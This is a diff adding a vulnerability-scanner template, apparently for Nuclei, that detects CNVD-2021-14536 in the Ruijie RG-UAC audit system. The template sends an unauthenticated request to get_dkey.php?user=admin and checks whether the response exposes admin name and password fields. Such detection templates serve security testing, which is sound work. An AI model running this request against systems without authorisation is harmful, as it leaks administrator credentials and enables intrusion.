@@ -1,0 +1,27 @@
+id: CNVD-2021-14536
+info:
+  name: Ruijie RG-UAC Unified Internet Behavior Management Audit System - Information Disclosure
+  severity: high
+  tags:
+  - cnvd2021
+  - cnvd
+  - ruijie
+  - disclosure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/get_dkey.php?user=admin'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"pre_define"'
+    - '"auth_method"'
+    - '"name"'
+    - '"password"'
+  - type: status
+    status:
+    - 200
